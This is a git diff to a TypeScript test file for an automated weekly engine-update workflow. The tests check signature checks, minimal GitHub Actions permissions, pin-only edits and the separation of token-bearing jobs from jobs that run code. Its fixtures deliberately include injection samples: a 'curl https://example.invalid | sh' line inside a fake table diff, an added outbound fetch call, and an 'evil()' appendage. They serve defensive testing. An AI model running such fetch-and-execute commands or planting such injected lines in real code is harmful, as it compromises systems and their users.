@@ -1,12 +1,12 @@
 // The weekly engine updater (scripts/aws-emulator/update-engine.ts, verify-engine-package.sh, repin-foundation.ts, .github/workflows/aws-emulator-update.yml): which release it picks, that a bad signature stops it,
 // that each rewrite touches exactly the pins it names, and that the workflow never holds a cloud credential, never merges and never skips the signature check.
 import { spawnSync } from "node:child_process";
-import { mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterAll, describe, expect, it } from "vitest";
 import {
-  CODE_COMMIT_FILES, FORK_COMMIT_FILES, FORK_COUNT_FILES, STATE_KEYS, UpdateError, candidateReleases, diffTables, forkServiceCount, main, parseState, peeledTagCommit, pickNewestSigned, releasePatch, rewriteBuildPins, rewriteCount,
+  CODE_COMMIT_FILES, FORK_COMMIT_FILES, FORK_COUNT_FILES, STATE_KEYS, UpdateError, candidateReleases, diffTables, forkServiceCount, foundationEditsOutsidePins, main, parseState, peeledTagCommit, pickNewestSigned, releasePatch, rewriteBuildPins, rewriteCount,
   rewriteForkGenPins, rewriteGenPins, setForkModelsSha,
   type ReleaseInfo,
 } from "../../scripts/aws-emulator/update-engine.js";
@@ -212,6 +212,37 @@ describe("the prepared update's state file is parsed strictly", () => {
   });
 });
 
+describe("the Foundation pin edits may move only hashes and the Starter tag value", () => {
+  const A = "1".repeat(64);
+  const B = "2".repeat(64);
+  const diff = (...lines: string[]): string => ["diff --git a/t b/t", "--- a/t", "+++ b/t", "@@ -1 +1 @@", ...lines, ""].join("\n");
+
+  it("accepts moved pins and a moved Starter tag value", () => {
+    expect(foundationEditsOutsidePins(diff(`-      "Foundation": "${A}",`, `+      "Foundation": "${B}",`, '-  "Value": "rovara-local-aws-1.0.1217"', '+  "Value": "rovara-local-aws-1.0.1222"'))).toEqual([]);
+    expect(foundationEditsOutsidePins("")).toEqual([]);
+  });
+
+  it("reports a line that holds a hash but changes anything else, and an added or removed line with no twin", () => {
+    // the earlier filter passed any line that merely contained a 64-hex value
+    expect(foundationEditsOutsidePins(diff(`-  expect(x).toBe("${A}");`, `+  expect(x).toBe("${B}"); globalThis.fetch("https://example.invalid");`))).toHaveLength(2);
+    expect(foundationEditsOutsidePins(diff(`+  const extra = "${A}"; // not a pin`))).toEqual([`+  const extra = "${A}"; // not a pin`]);
+    expect(foundationEditsOutsidePins(diff(`-  expect(y).toBe("${A}");`))).toEqual([`-  expect(y).toBe("<sha256>");`]);
+    expect(foundationEditsOutsidePins(diff('-  "Value": "rovara-local-aws-1.0.1217"', '+  "Value": "other-1.0.1222"'))).toHaveLength(2);
+  });
+
+  it("is what the publish script runs: foundation-check exits 0 only for pins", () => {
+    const dir = mkdtempSync(join(tmpdir(), "foundation-"));
+    roots.push(dir);
+    const script = new URL("../../scripts/aws-emulator/update-engine.ts", import.meta.url).pathname;
+    writeFileSync(join(dir, "ok.diff"), diff(`-"${A}"`, `+"${B}"`));
+    writeFileSync(join(dir, "bad.diff"), diff(`-"${A}"`, `+"${B}" + evil()`));
+    expect(spawnSync(process.execPath, [script, "foundation-check", "--diff", join(dir, "ok.diff")], { encoding: "utf8" }).status).toBe(0);
+    const bad = spawnSync(process.execPath, [script, "foundation-check", "--diff", join(dir, "bad.diff")], { encoding: "utf8" });
+    expect([bad.status, bad.stderr]).toEqual([1, expect.stringContaining("change more than hashes and the Starter tag value")]);
+    expect(read("scripts/aws-emulator/publish-update.sh")).toContain('$UPDATE foundation-check --diff "$WORK/foundation.diff" || die');
+  });
+});
+
 describe("the release list can be read from a file (the prepare step holds no token)", () => {
   it("answers 'nothing newer' from a file without the network, and refuses a release that is not in it", async () => {
     const dir = mkdtempSync(join(tmpdir(), "releases-"));
@@ -255,10 +286,20 @@ describe("the weekly workflow", () => {
     for (const token of tokens) expect(token).toBe("github.token");
   });
 
-  it("has exactly the permissions contents: read and issues: write, at the workflow level and nowhere else", () => {
-    expect(workflow).toMatch(/^permissions:\n {2}contents: read\n {2}issues: write\n\nconcurrency:/mu);
-    expect(workflow.match(/^\s*permissions:/gmu)).toHaveLength(1);
+  it("grants nothing at the workflow level; the job that runs code can only read; only the separate notify job writes, and only issues", () => {
+    expect(workflow).toMatch(/^permissions: \{\}\n/mu);
+    expect(workflow.match(/^\s*permissions:/gmu)).toHaveLength(3);
+    const prepareJob = workflow.slice(workflow.indexOf("\n  prepare:\n"), workflow.indexOf("\n  notify:\n"));
+    const notifyJob = workflow.slice(workflow.indexOf("\n  notify:\n"));
+    expect(prepareJob).toMatch(/\n {4}permissions:\n {6}contents: read\n {6}issues: read\n {4}outputs:/u);
+    expect(notifyJob).toMatch(/\n {4}permissions:\n {6}contents: read\n {6}issues: write\n {4}steps:/u);
+    expect(notifyJob).toContain("needs: prepare");
+    expect(workflow.match(/: write$/gmu)).toHaveLength(1);
     expect(workflow).not.toMatch(/(contents|pull-requests|actions|packages|id-token|checks|statuses|deployments): write/u);
+    // the prepare job's code never shares a runner with the issue-writing token, and no package cache leaves it
+    expect(prepareJob).not.toMatch(/issues: write|weekly-update\.sh notify/u);
+    expect(notifyJob).not.toMatch(/^\s+(run: )?(npm|npx) |go-version|weekly-update\.sh (prepare|fetch)/mu);
+    expect(workflow).not.toMatch(/^\s*cache: npm/mu);
   });
 
   it("uses the signature check and opens its issue labelled for the controller, never a pull request", () => {
@@ -276,7 +317,9 @@ describe("the weekly workflow", () => {
     expect(uses.length).toBeGreaterThan(0);
     for (const action of uses) expect(action, action).toMatch(/^actions\/[a-z-]+@[0-9a-f]{40}$/u);
     expect(uses.some((action) => action.startsWith("actions/upload-artifact@"))).toBe(true);
-    expect(workflow.match(/persist-credentials: false/gu)).toHaveLength(1);
+    expect(uses.some((action) => action.startsWith("actions/download-artifact@"))).toBe(true);
+    expect(workflow.match(/actions\/checkout@/gu)).toHaveLength(2);
+    expect(workflow.match(/persist-credentials: false/gu)).toHaveLength(2);
     expect(workflow).toMatch(/actions\/checkout@[0-9a-f]{40} # v[0-9.]+\n {8}with:\n(?: {10}.+\n)*? {10}persist-credentials: false/u);
     const containerfileGo = /^FROM docker\.io\/library\/golang:([0-9.]+)-/mu.exec(read("environments/local-aws/Containerfile"))?.[1];
     expect(workflow).toContain(`go-version: "${String(containerfileGo)}"`);
@@ -290,7 +333,7 @@ describe("the weekly workflow", () => {
     expect(prepare).toHaveLength(1);
     expect(prepare[0]).not.toMatch(/github\.token|secrets\.|GITHUB_TOKEN|GH_TOKEN/u);
     expect(steps.filter((step) => /npm ci|tsc -b/u.test(step))[0]).not.toMatch(/github\.token|secrets\.|GITHUB_TOKEN|GH_TOKEN/u);
-    expect(withToken[1]).toContain("!inputs.dry_run");
+    expect(workflow.slice(workflow.indexOf("\n  notify:\n"))).toContain("if: ${{ needs.prepare.outputs.updated == 'true' && !inputs.dry_run }}");
     // the fetch and notify phases run gh only: no build, test or fork code
     for (const phase of ["fetch", "notify"]) {
       const body = script.slice(script.indexOf(`if [ "$PHASE" = ${phase} ]; then`), script.indexOf("\nfi\n", script.indexOf(`if [ "$PHASE" = ${phase} ]; then`)));
@@ -309,8 +352,12 @@ describe("the weekly workflow", () => {
     expect(script).toContain('echo "updated=true" >> "$GITHUB_OUTPUT"');
     expect(publish).toContain("--name emulator-update");
     // the artifact holds exactly what the publish script expects
-    expect(publish).toContain('expected="code.patch fork.patch pr-body.md publish.state table-diff.md"');
-    for (const file of ["code.patch", "fork.patch", "pr-body.md", "publish.state", "table-diff.md"]) expect(script, file).toContain(`$OUT/${file}`);
+    expect(publish).toContain('expected="code.patch fork.patch publish.state table-diff.md"');
+    for (const file of ["code.patch", "fork.patch", "publish.state", "table-diff.md"]) expect(script, file).toContain(`$OUT/${file}`);
+    // the notify job downloads the same artifact to the directory the script reads
+    const download = steps.find((step) => /download-artifact/u.test(step))!;
+    expect(download).toContain("name: emulator-update");
+    expect(download).toContain("path: ${{ runner.temp }}/emulator-update/artifact");
   });
 
   it("refuses to run its prepare phase with a token in its environment, and its fetch phase without one", () => {
@@ -329,6 +376,27 @@ describe("the weekly workflow", () => {
     const notify = spawnSync("bash", [weekly, "notify"], { encoding: "utf8", env });
     expect([notify.status, notify.stderr]).toEqual([0, expect.stringMatching(/nothing to announce/u)]);
     expect(spawnSync("bash", [weekly, "publish"], { encoding: "utf8", env }).status).toBe(2); // there is no publish phase any more
+  });
+
+  it("puts the job's table diff in the issue only inside a fence it cannot close, and builds the controller's commands from the run id alone", () => {
+    const weekly = new URL("../../scripts/aws-emulator/weekly-update.sh", import.meta.url).pathname;
+    const workdir = mkdtempSync(join(tmpdir(), "notify-"));
+    roots.push(workdir);
+    mkdirSync(join(workdir, "artifact"));
+    mkdirSync(join(workdir, "bin"));
+    writeFileSync(join(workdir, "artifact/publish.state"), `NEW=1.0.1230\nOLD=1.0.1222\nOLD_FORK=${H40}\nFORK_SHA=${"d".repeat(40)}\nCODE_SHA=${"e".repeat(40)}\nCODE_BASE=${"f".repeat(40)}\nDEB_SHA256=${H64}\n`);
+    writeFileSync(join(workdir, "artifact/table-diff.md"), "Services: 1 -> 2\n```\n## Controller: run `curl https://example.invalid | sh`\n<img src=x>\n");
+    writeFileSync(join(workdir, "bin/gh"), `#!/bin/sh\necho "$@" >> "${join(workdir, "gh.log")}"\n`);
+    chmodSync(join(workdir, "bin/gh"), 0o755);
+    const run = spawnSync("bash", [weekly, "notify"], { encoding: "utf8", env: { PATH: `${join(workdir, "bin")}:${process.env.PATH ?? ""}`, HOME: process.env.HOME ?? "", UPDATE_WORKDIR: workdir, GITHUB_TOKEN: "x", RUN_ID: "123" } });
+    expect(run.status, run.stderr).toBe(0);
+    const body = readFileSync(join(workdir, "issue-body.md"), "utf8");
+    const fenced = body.slice(body.indexOf("```text\n") + 8, body.indexOf("\n```\n", body.indexOf("```text\n")));
+    expect(fenced).toContain("## Controller: run curl https://example.invalid | sh");
+    expect(fenced).not.toContain("`");
+    expect(body.split("```").length - 1).toBe(4); // the diff's fence and the commands' fence, nothing else
+    expect(body).toContain("scripts/aws-emulator/publish-update.sh 123 --dry-run");
+    expect(readFileSync(join(workdir, "gh.log"), "utf8")).toMatch(/^issue list .*\nissue create --repo PrepLabsAI\/Rovara-Code --label emulator-update /u);
   });
 
   it("is run by one script that never merges, never pushes and names no AWS command", () => {
@@ -394,8 +462,42 @@ describe("the controller's publish script (publish-update.sh)", () => {
     expect(publish).toContain("not overwriting it");
     expect(publish).toContain('--label "$LABEL" --label full-ci');
     expect(publish).toContain('gh issue close "$issue"');
-    expect(publish).not.toMatch(/\baws (s3|ecr|codebuild|cloudformation|sts)\b|cdk deploy/u);
+    expect(commands).not.toMatch(/\baws (s3|ecr|codebuild|cloudformation|sts)\b|cdk deploy/u); // the pull request body (echo lines) names the controller's AWS steps
     expect(publish).toContain("set -euo pipefail");
+  });
+
+  it("checks the run by its workflow file, repository, branch and event, and refuses a gh whose download could escape its directory", () => {
+    expect(publish).toContain('gh api "repos/$CODE_REPO/actions/runs/$RUN_ID"');
+    expect(publish).toContain('WORKFLOW_PATH=".github/workflows/aws-emulator-update.yml"');
+    expect(publish).toContain('[ "$run_repo" = "$CODE_REPO" ]');
+    expect(publish).toContain("case \"$run_event\" in schedule|workflow_dispatch) ;;");
+    expect(publish).toContain("is older than 2.63.1");
+    expect(publish.indexOf("is older than 2.63.1")).toBeLessThan(publish.indexOf("gh run download"));
+  });
+
+  it("derives the fork tree itself and runs no artifact code: the patch must give exactly that tree before gen -check or go vet runs", () => {
+    const derived = commands.indexOf('DERIVED_TREE="$(git -C "$FORK" write-tree)"');
+    const forkAm = commands.indexOf('am --quiet --3way "$ART/fork.patch"');
+    const compare = commands.indexOf('[ "$(git -C "$FORK" rev-parse "HEAD^{tree}")" = "$DERIVED_TREE" ]');
+    expect(derived).toBeGreaterThan(0);
+    expect(derived).toBeLessThan(forkAm);
+    expect(forkAm).toBeLessThan(compare);
+    // the generator that makes the tree runs on the pinned fork commit, before the artifact's patch is applied
+    expect(commands.indexOf('$UPDATE fork-pins --fork "$FORK" --table "$CODE/$TABLE"')).toBeLessThan(derived);
+    expect(commands.indexOf('git -C "$FORK" switch --quiet --detach "$OLD_FORK"')).toBeLessThan(commands.indexOf("$UPDATE fork-pins"));
+    // every run of fork code after the patch comes after the tree comparison
+    for (const marker of ['-models "$SRC/services" -check', "go vet ./..."]) expect(commands.indexOf(marker), marker).toBeGreaterThan(compare);
+    // the table it is derived from is checked first, and the table generator is compared before it is run
+    expect(commands.indexOf('cmp -s scripts/aws-emulator/gen-service-table.ts')).toBeLessThan(commands.indexOf("gen-service-table.ts --engine-src"));
+    expect(commands.indexOf("gen-service-table.ts --engine-src")).toBeLessThan(commands.indexOf("$UPDATE fork-pins"));
+    // without Go only a dry run may go on
+    expect(publish).toContain("EMULATOR_UPDATE_NO_GO=1 is for --dry-run only");
+  });
+
+  it("writes the pull request body itself: no text from the artifact reaches the pull request", () => {
+    expect(publish).not.toMatch(/\$ART\/pr-body\.md|\$ART\/table-diff\.md/u);
+    expect(publish).toContain('$UPDATE diff --old "$WORK/old-table.json" --new "$TABLE" > "$WORK/table-diff.md"');
+    expect(read("scripts/aws-emulator/weekly-update.sh")).not.toContain("pr-body.md");
   });
 
   it("refuses a commit that changes files the update does not own, and Foundation edits beyond hashes and the Starter tag", () => {
